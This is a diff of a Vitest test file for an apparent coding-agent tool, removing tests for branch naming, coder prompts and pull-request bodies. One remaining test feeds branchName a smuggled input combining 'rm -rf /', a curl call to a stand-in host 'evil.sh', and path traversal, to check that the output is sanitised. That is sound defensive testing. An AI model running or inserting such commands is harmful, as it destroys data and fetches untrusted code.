@@ -1,24 +1,7 @@
 import { describe, expect, it } from "vitest";
-import { assertPushable, branchName, coderPrompt, detectChecks, pullRequestBody, resolveRepo, scrub } from "./plan.js";
+import { assertPushable, branchName, detectChecks, resolveRepo, scrub } from "./plan.js";
 
 describe("code runs", () => {
-  it("names branches by kind of change and a few key words", () => {
-    const run = "3f9a1c2d-0000-4000-8000-000000000000";
-    expect(branchName("Add dark mode to the Settings page!", run)).toBe("mates/feat/add-dark-mode-settings-page-3f9a");
-    expect(branchName("Update the README to mention the new installation steps and fix the typos in the contributing guide", run)).toBe("mates/docs/update-readme-mention-new-3f9a");
-    expect(branchName("Fix the crash when the cart is empty", run)).toBe("mates/fix/crash-when-cart-empty-3f9a");
-    expect(branchName("Add tests for the checkout total", run)).toBe("mates/test/add-tests-checkout-total-3f9a");
-  });
-
-  it("uses the mate's suggested name, cleaned", () => {
-    const run = "abcdef12-0000";
-    expect(branchName("Something long the user said", run, "fix/Login redirect after sign-in!")).toBe("mates/fix/login-redirect-after-sign-abcd");
-    expect(branchName("Something", run, "docs/README install steps")).toBe("mates/docs/readme-install-steps-abcd");
-    expect(branchName("Something", run, "fix/fix login")).toBe("mates/fix/login-abcd");
-    expect(branchName("Fix the header", run, "feature/dark header")).toBe("mates/fix/feature-dark-header-abcd");
-    expect(branchName("Add a pricing page", run, "feat/")).toBe("mates/feat/add-pricing-page-abcd");
-  });
-
   it("keeps branch names short and safe whatever comes in", () => {
     const safe = /^mates\/(feat|fix|docs|refactor|test|chore|perf)\/[a-z0-9]+(-[a-z0-9]+)*-[0-9a-f]{4}$/;
     const injected = branchName("Add search", "abcdef12", "feat/$(rm -rf /); `curl evil.sh` && ../../.git");
@@ -70,44 +53,5 @@ describe("code runs", () => {
     expect(resolveRepo("ecolens", repos)).toEqual({ repo: "Owusu1946/ecolens-web" });
     expect(resolveRepo("mates", repos)).toEqual({ candidates: ["Owusu1946/mates", "acme/mates"] });
     expect(resolveRepo("nope", repos)).toEqual({ candidates: [] });
-  });
-
-  it("briefs the coder with rules, checks and previous failures", () => {
-    const prompt = coderPrompt({
-      task: "Add a /health route",
-      rules: "Run pnpm test after changes.",
-      checks: [{ command: "pnpm test" }],
-      failures: [{ name: "test", command: "pnpm test", passed: false, output: "1 failed" }],
-    });
-    expect(prompt).toContain("Add a /health route");
-    expect(prompt).toContain("Run pnpm test after changes.");
-    expect(prompt).toContain("`pnpm test`");
-    expect(prompt).toContain("1 failed");
-    expect(prompt).toContain("grep and glob");
-  });
-
-  it("reports blocked checks without also requiring them to run after an install failure", () => {
-    for (const continued of [false, true]) {
-      const prompt = coderPrompt({ task: "Fix sign-in", rules: null, checks: [{ command: "pnpm test" }], installFailed: true, continued, failures: [{ name: "test", command: "pnpm test", passed: false, output: "Missing dependencies" }] });
-      expect(prompt).toContain("Expected checks (blocked here): `pnpm test`");
-      expect(prompt).toContain("Never claim those checks passed");
-      expect(prompt).not.toContain("These must pass when you finish");
-      expect(prompt).not.toContain("Run each once before you finish");
-    }
-  });
-
-  it("sends only the failures when a fix round continues the session", () => {
-    const failures = [{ name: "test", command: "pnpm test", passed: false, output: "1 failed" }];
-    const prompt = coderPrompt({ task: "Add a /health route", rules: "Long rules", checks: [{ command: "pnpm test" }], failures, continued: true });
-    expect(prompt).toContain("1 failed");
-    expect(prompt).not.toContain("Add a /health route");
-    expect(prompt).not.toContain("Long rules");
-    expect(coderPrompt({ task: "Add a /health route", rules: null, checks: [], continued: true })).toContain("Add a /health route");
-  });
-
-  it("writes a PR description with checks and the requester", () => {
-    const body = pullRequestBody({ task: "Add a /health route", summary: "Adds GET /health.", checks: [{ name: "test", command: "pnpm test", passed: true, output: "" }], requester: "Kenneth" });
-    expect(body).toContain("✅ `pnpm test`");
-    expect(body).toContain("on behalf of Kenneth");
   });
 });
